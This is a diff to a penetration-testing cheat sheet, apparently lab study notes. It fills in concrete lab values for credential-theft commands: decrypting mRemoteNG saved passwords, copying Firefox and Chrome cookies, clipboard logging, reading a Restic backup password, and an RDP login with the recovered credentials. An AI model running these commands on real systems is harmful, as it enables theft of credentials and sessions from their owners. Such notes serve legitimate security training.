@@ -206,7 +206,7 @@ After extraction:
 
 ```bash
 # Verify mRemoteNG creds
-xfreerdp /v:<IP> /u:<User> /p:<DecryptedPass>
+xfreerdp /v:172.16.5.25 /u:forend /p:<DecryptedPass>
 
 # Verify Cookie
 # Inject via Cookie-Editor and check for authenticated dashboard
@@ -259,9 +259,9 @@ WINDOWS PILLAGING
 |Goal|Command|
 |---|---|
 |Find mRemoteNG|`dir /s C:\Users\*\AppData\Roaming\mRemoteNG\confCons.xml`|
-|Decrypt mRemoteNG|`python3 mremoteng_decrypt.py -s "<hash>" -p "mR3m"`|
+|Decrypt mRemoteNG|`python3 mremoteng_decrypt.py -s "2b576acbe6bcfda7294d6bd18041b8fe" -p "mR3m"`|
 |Firefox Cookies|`copy $env:APPDATA\Mozilla\...\cookies.sqlite .`|
-|Chrome Cookies|`Invoke-SharpChromium -Command "cookies <domain>"`|
+|Chrome Cookies|`Invoke-SharpChromium -Command "cookies inlanefreight.local"`|
 |Clipboard Log|`Invoke-ClipboardLogger`|
 |Check Restic PW|`echo $env:RESTIC_PASSWORD`|
 |List Restic Snaps|`restic.exe -r <path> snapshots`|
